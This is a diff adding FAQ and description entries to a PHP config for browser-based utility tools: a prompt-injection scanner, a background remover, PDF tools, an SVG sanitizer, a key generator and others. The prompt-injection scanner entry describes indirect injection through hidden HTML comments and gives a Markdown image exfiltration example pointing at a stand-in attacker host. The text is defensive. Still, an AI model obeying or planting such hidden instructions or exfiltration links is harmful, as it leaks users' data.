@@ -1280,5 +1280,255 @@ return [
                 'answer' => 'The scanner detects emails, phone numbers, Luhn-valid credit cards, SSNs, API keys (sk-, ghp_, AKIA), JWT tokens, optional IPv4 addresses, and any custom words or names you specify.'
             ]
         ]
+    ],
+    'ai-prompt-injection-secret-scanner' => [
+        'question' => 'What Is the AI Prompt Injection & Secret Leak Scanner?',
+        'description' => [
+            'Toolzy’s AI Prompt Injection & Secret Leak Scanner audits LLM prompts, RAG documents, scraped web content, and `.env` debug logs locally in your browser before you send them to AI assistants or agent pipelines.',
+            'It detects direct jailbreak overrides, hidden HTML comment indirect injections, remote Markdown data-exfiltration image links, zero-width Unicode smuggling, Base64-encoded attack strings, known provider API keys (OpenAI, Anthropic, Google, Hugging Face, Groq, Slack, SendGrid, GitHub, AWS, Stripe, JWTs, DB URIs), and unknown high-entropy tokens using Shannon entropy scoring—then produces a one-click sanitized safe copy or .txt export.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Is it safe to paste sensitive logs or prompts containing API keys here?',
+                'answer' => 'Yes. Everything executes 100% client-side in your browser using JavaScript. Zero characters are sent to external servers—though if a live production key was already pasted elsewhere, you should always rotate it.'
+            ],
+            [
+                'question' => 'What is indirect prompt injection via HTML comments or Markdown images?',
+                'answer' => 'Attackers embed hidden commands inside web pages, PDFs, or emails—for example inside `<!-- ... -->` comments or `![alt](https://evil.site?leak=...)` Markdown images—to hijack AI agents reading RAG context.'
+            ],
+            [
+                'question' => 'How does Shannon entropy detection find unknown secrets?',
+                'answer' => 'Real random API tokens and webhook secrets distribute characters evenly (high bits-per-character randomness above ~4.25 bits), allowing the scanner to flag unlabeled tokens that standard regex prefixes might miss.'
+            ],
+            [
+                'question' => 'Does the tool remove invisible zero-width Unicode characters?',
+                'answer' => 'Yes. The Sanitized Safe Output tab automatically strips zero-width spaces, bidirectional overrides (`U+200B–U+200F`, `U+202A–U+202E`, `U+FEFF`), redacted secret strings, and optionally HTML comments / Markdown exfil links.'
+            ]
+        ]
+    ],
+    'ai-background-remover' => [
+        'question' => 'What Is the Free Offline AI Background Remover?',
+        'description' => [
+            'Toolzy’s Free AI Background Remover removes photo backgrounds completely inside your browser using local neural alpha-matting segmentation (`Xenova/modnet`) via ONNX/WebAssembly—with zero server uploads, zero credits, and zero watermarks.',
+            'For simple logos, signatures, and white-background product shots, you can also switch to the Instant 0-MB Corner Color Key engine without downloading any neural model, tune cutoff threshold and edge softness sliders in real time, preview transparent/white/dark/custom backdrops, and download full-resolution PNG or WebP files.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Are my photos uploaded to external servers?',
+                'answer' => 'Never. Both neural segmentation (`Xenova/modnet`) and instant color-key masking execute 100% locally inside your browser.'
+            ],
+            [
+                'question' => 'Does it compress my image resolution or add a watermark like free tiers on other sites?',
+                'answer' => 'No. Your exported transparent PNG or WebP keeps your photo’s full original pixel dimensions with zero watermarks or daily credit caps.'
+            ],
+            [
+                'question' => 'When should I use the Instant 0-MB Color Key button instead of the AI model?',
+                'answer' => 'Use Instant Corner Color Key (or Pick Key Color From Image Click for custom green-screen/backdrop pixels) for signatures, vector-style logos, or products shot on solid studio backdrops—it runs instantaneously with zero model download.'
+            ],
+            [
+                'question' => 'Can I replace the removed background with a solid studio color?',
+                'answer' => 'Yes. Choose Transparent, White, Dark Slate, Studio Blue, or any custom hex color picker value before downloading PNG or WebP.'
+            ]
+        ]
+    ],
+    'llm-schema-toon-optimizer' => [
+        'question' => 'What Is the JSON to TOON, JSON Schema, Zod & Pydantic Converter?',
+        'description' => [
+            'Toolzy’s LLM Schema & TOON Optimizer helps AI engineers shrink prompt context costs and enforce reliable Structured Outputs. It encodes verbose JSON arrays of uniform objects into compact TOON (Token-Oriented Object Notation), cutting repeated JSON keys by 35–60% in token count.',
+            'From the exact same JSON payload, the workbench also infers strict Draft 2020-12 JSON Schema (with `additionalProperties: false` for OpenAI/Anthropic Structured Outputs), TypeScript Zod schemas, and Python Pydantic v2 `BaseModel` classes locally in your browser.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'What is TOON (Token-Oriented Object Notation)?',
+                'answer' => 'TOON is a compact, human-readable tabular notation designed for LLMs. Instead of repeating every field name inside every JSON object in an array, it declares keys once in the header row (`orders[4]{id,customer,total}:`) followed by delimited rows.'
+            ],
+            [
+                'question' => 'How many tokens does TOON save compared to standard JSON?',
+                'answer' => 'On uniform arrays of objects such as database query results, API logs, or e-commerce tables, TOON typically saves 35% to 60% of input tokens compared to formatted JSON.'
+            ],
+            [
+                'question' => 'Does the generated JSON Schema work with OpenAI and Claude Structured Outputs?',
+                'answer' => 'Yes. The generator automatically populates `required` arrays and sets `additionalProperties: false` on object definitions to satisfy strict structured-output validators.'
+            ],
+            [
+                'question' => 'Is my JSON payload sent to a backend API?',
+                'answer' => 'No. Parsing, token comparison against both Pretty and Minified JSON, bidirectional TOON ↔ JSON conversion, Zod generation, and Pydantic generation all happen 100% locally in JavaScript.'
+            ]
+        ]
+    ],
+    'exif-metadata-viewer-privacy-stripper' => [
+        'question' => 'What Is the EXIF Metadata Viewer & GPS Location Privacy Stripper?',
+        'description' => [
+            'Photos captured on smartphones and digital cameras silently embed hidden EXIF headers containing exact GPS latitude/longitude coordinates, altitude, camera serial numbers, lens model, software, and timestamps.',
+            'Toolzy’s client-side inspector parses JPEG EXIF/TIFF/GPS/XMP and PNG metadata chunks directly in browser memory, links discovered GPS coordinates on OpenStreetMap so you can audit exposure, and lets you strip tracking metadata losslessly (or via clean canvas re-encode) across single photos or ZIP batches.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Does stripping EXIF reduce photo quality?',
+                'answer' => 'When using Lossless Header Strip mode on JPEG or PNG images, Toolzy removes sensitive APP1 EXIF/XMP and PNG text chunks directly from the binary file without re-compressing image pixels.'
+            ],
+            [
+                'question' => 'What hidden data can smartphones leave inside photos?',
+                'answer' => 'Smartphones often store exact home or office GPS coordinates, altitude, phone make/model, original capture date/time, camera lens specs, and editing app signatures.'
+            ],
+            [
+                'question' => 'Can I clean multiple photos at once?',
+                'answer' => 'Yes. Drop or select a batch of JPEG, PNG, or WebP images and click "Strip All & Download" to package all sanitized images into a single `.zip` file locally.'
+            ],
+            [
+                'question' => 'Are my private photos uploaded anywhere to read EXIF data?',
+                'answer' => 'Never. Toolzy reads the binary `ArrayBuffer` locally inside your browser tab with zero network transfers.'
+            ]
+        ]
+    ],
+    'svg-optimizer-jsx-converter' => [
+        'question' => 'What Is the SVG Optimizer, Sanitizer & React JSX Converter?',
+        'description' => [
+            'Design tools like Figma, Adobe Illustrator, and Sketch frequently export bloated SVG files filled with XML headers, `<metadata>` blocks, editor namespaces, empty `<g>` wrappers, and over-precise 6-decimal coordinates.',
+            'Toolzy’s client-side SVG Optimizer cleans, minifies, rounds float precision, strips unsafe `<script>` or inline event handlers, optionally swaps colors to `currentColor`, and outputs clean Optimized SVG, TypeScript-ready React JSX, CSS `data:image/svg+xml` Data URIs, and Vue 3 SFC templates.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Does this tool sanitize untrusted SVGs against XSS?',
+                'answer' => 'Yes. During optimization, any `<script>`, `<foreignObject>`, and inline `on*=` attributes are automatically stripped before previewing or exporting.'
+            ],
+            [
+                'question' => 'What does the React JSX converter transform automatically?',
+                'answer' => 'It converts HTML attributes to valid JSX (`class` to `className`, `stroke-width` to `strokeWidth`, `stroke-linecap` to `strokeLinecap`, `xlink:href` to `xlinkHref`) and wraps the SVG in a typed `React.FC<React.SVGProps<SVGSVGElement>>` component.'
+            ],
+            [
+                'question' => 'Why should I use `currentColor` for UI icons?',
+                'answer' => 'Replacing hardcoded hex fills or strokes with `currentColor` allows icons to automatically inherit CSS text color classes such as Tailwind `text-blue-600` or Bootstrap `text-primary`.'
+            ],
+            [
+                'question' => 'How much file size reduction can I expect?',
+                'answer' => 'Typical Figma and Illustrator icons shrink by 30% to 70% once editor metadata, redundant groups, and high-precision decimal digits are cleaned.'
+            ]
+        ]
+    ],
+    'screen-webcam-recorder-no-watermark' => [
+        'question' => 'What Is the Free Online Screen, Webcam & Mic Recorder?',
+        'description' => [
+            'Toolzy’s Screen, Webcam & Mic Recorder captures your full monitor, application window, or browser tab right from your browser—with optional Picture-in-Picture circular webcam overlay and mixed system + microphone audio.',
+            'Unlike cloud screen recorders that restrict you to 5-minute limits or stamp logos across your video, Toolzy runs 100% locally with zero watermarks, instant WebM download, optional start/end seconds trimming, and built-in FFmpeg WebAssembly conversion to crisp H.264 MP4.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Does this screen recorder add any watermark or recording time limit?',
+                'answer' => 'No. Recordings have zero watermarks and no artificial duration caps—limited only by your device’s available memory.'
+            ],
+            [
+                'question' => 'Can I record both my screen audio and microphone voiceover together?',
+                'answer' => 'Yes. Enable both "Include System / Tab Audio" and "Include Microphone Voiceover" to mix both audio tracks cleanly in real time using Web Audio API.'
+            ],
+            [
+                'question' => 'Can I export MP4 instead of WebM?',
+                'answer' => 'Yes. After stopping your recording, you can download WebM immediately or click "Convert & Download MP4" to transcode locally in your browser via FFmpeg WebAssembly (with optional start/end trimming).'
+            ],
+            [
+                'question' => 'Is any screen footage uploaded to Toolzy servers?',
+                'answer' => 'Never. Every frame and audio sample remains strictly inside your browser memory.'
+            ]
+        ]
+    ],
+    'pdf-splitter-extractor-rotator' => [
+        'question' => 'What Is the Offline PDF Splitter, Page Extractor & Rotator?',
+        'description' => [
+            'Toolzy’s PDF Splitter, Page Extractor, Rotator & Reorder Studio gives you a visual thumbnail workspace to manage multi-page PDF documents completely offline inside your browser.',
+            'Select pages with clicks or range expressions (`1-3, 5, 8-10`), rotate sideways scans by 90°, reorder or duplicate pages, extract selected pages into a clean new PDF, or split every page into individual PDFs bundled in a single ZIP archive—preserving original lossless vector quality.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Does splitting or rotating re-compress text into blurry images?',
+                'answer' => 'No. Page thumbnails are rendered solely for visual preview, while actual splitting, extracting, rotating, and reordering use `pdf-lib` to copy vector pages, fonts, and links losslessly.'
+            ],
+            [
+                'question' => 'How do page range expressions work?',
+                'answer' => 'Enter comma-separated numbers and ranges such as `1-3, 5, 8-10` in the Pages box and click Select, or use the Odd, Even, Invert, and All quick selection presets.'
+            ],
+            [
+                'question' => 'Can I split a PDF into individual one-page files?',
+                'answer' => 'Yes. Click "Split Every Page (ZIP)" to export every selected (or all) pages as separate numbered PDF files packaged inside a single `.zip` download.'
+            ],
+            [
+                'question' => 'Are confidential PDFs uploaded to any server?',
+                'answer' => 'Never. Both PDF rendering (`pdf.js`) and lossless PDF assembly (`pdf-lib`) run 100% locally in your browser.'
+            ]
+        ]
+    ],
+    'markdown-html-to-clean-pdf' => [
+        'question' => 'What Is the Markdown & HTML to Clean PDF Studio?',
+        'description' => [
+            'Toolzy’s Markdown & HTML to Clean PDF Studio converts Markdown notes, technical specs, freelancer invoices, resumes, and HTML templates into clean, print-ready A4 or US Letter documents in real time.',
+            'Instead of blurry screenshot-based PDFs or watermarked SaaS exports, it renders crisp print typography so your browser’s vector PDF engine produces searchable, selectable-text PDFs with clickable links—alongside downloadable standalone styled HTML.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Will text inside my exported PDF be crisp and selectable?',
+                'answer' => 'Yes. Exporting through the dedicated vector print frame produces true vector PDFs with crisp typography, selectable/copyable text, and working hyperlinks—never blurry raster images.'
+            ],
+            [
+                'question' => 'Does it add a "Generated by" watermark or footer ad?',
+                'answer' => 'Never. Every invoice, CV, proposal, and spec you export is 100% clean and watermark-free.'
+            ],
+            [
+                'question' => 'What Markdown syntax features are supported?',
+                'answer' => 'Headings (`#`–`######`), bold/italic/strikethrough, fenced code blocks, GFM tables, blockquotes, task lists (`- [x]`), ordered/unordered lists, horizontal rules, and external links are supported—plus Raw HTML mode.'
+            ],
+            [
+                'question' => 'Is pasted HTML sanitized before previewing?',
+                'answer' => 'Yes. Unsafe `<script>`, `<iframe>`, and `on*=` handler attributes are automatically stripped in Raw HTML mode.'
+            ]
+        ]
+    ],
+    'ssh-key-env-secret-entropy-generator' => [
+        'question' => 'What Is the SSH Keypair, .env Secret & Passphrase Entropy Generator?',
+        'description' => [
+            'Toolzy’s Cryptographic Key & Secret Generator uses your browser’s native Web Crypto CSPRNG (`crypto.subtle` and `crypto.getRandomValues`) to create OpenSSH `Ed25519`, `ECDSA P-256`, and `RSA-2048/4096` keypairs alongside SHA-256 fingerprints completely offline.',
+            'It also generates ready-to-paste production `.env` secrets (Laravel `APP_KEY`, Django `SECRET_KEY`, 256-bit JWT keys, webhook HMAC secrets, DB passwords), unbiased Diceware passphrases, and includes a live Password Entropy & GPU Crack-Time Analyzer.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Can anyone intercept my generated SSH private key?',
+                'answer' => 'No. All key generation happens inside your browser’s native Web Crypto engine with zero network calls. Close the tab after downloading your private key so nothing persists.'
+            ],
+            [
+                'question' => 'Which SSH key type should I choose?',
+                'answer' => 'Ed25519 is recommended for modern GitHub, GitLab, and Linux OpenSSH servers because it provides high security with short keys and fast verification. RSA-2048/4096 and ECDSA P-256 are available for legacy compatibility.'
+            ],
+            [
+                'question' => 'How is Laravel APP_KEY generated?',
+                'answer' => 'It uses 32 cryptographically random bytes (256 bits) from `crypto.getRandomValues` encoded as `base64:...`, matching `php artisan key:generate` AES-256-CBC expectations.'
+            ],
+            [
+                'question' => 'How does the Password Entropy Analyzer calculate crack time?',
+                'answer' => 'It evaluates character pool size, string length, and predictable sequences/repeats to estimate effective entropy bits against an aggressive offline GPU cracking benchmark (~100 billion guesses/sec).'
+            ]
+        ]
+    ],
+    'curl-openapi-code-generator' => [
+        'question' => 'What Is the cURL & OpenAPI 3.0 to Fetch, Laravel Http & Python Generator?',
+        'description' => [
+            'Toolzy’s cURL & OpenAPI Code Generator parses multiline `curl` commands or full OpenAPI 3.0 JSON specifications directly inside your browser and outputs idiomatic API client code across 6 targets.',
+            'Instantly generate clean JavaScript `fetch`, PHP Laravel `Http::` facade chains, Python `requests`, Axios, Go `net/http`, and TypeScript request payload interfaces—without leaking Bearer tokens or internal API endpoints to third-party web converters.'
+        ],
+        'faqs' => [
+            [
+                'question' => 'Is it safe to paste cURL commands containing Bearer tokens here?',
+                'answer' => 'Yes. All parsing and code generation run 100% locally inside your browser with zero server transmission.'
+            ],
+            [
+                'question' => 'Which cURL flags are supported?',
+                'answer' => 'It parses multiline backslashes, `-X`/`--request`, `-H`/`--header`, `-d`/`--data`/`--data-raw`/`--data-binary`/`--data-urlencode`, `-u user:pass` Basic Auth, `-b`/`--cookie`, `-F` form flags, and `--url`.'
+            ],
+            [
+                'question' => 'Can I browse endpoints from a full OpenAPI 3.0 JSON file?',
+                'answer' => 'Yes. Paste any OpenAPI 3.0 JSON spec (or upload a `.json` file) and pick any path/method from the endpoint selector to generate code with inferred sample request bodies.'
+            ],
+            [
+                'question' => 'Does it support Laravel Http facade syntax?',
+                'answer' => 'Yes. It outputs clean Laravel `Http::withHeaders([...])->post($url, [...])->throw()->json()` calls alongside JavaScript Fetch, Python Requests, Axios, Go net/http, and TypeScript interfaces.'
+            ]
+        ]
     ]
 ];
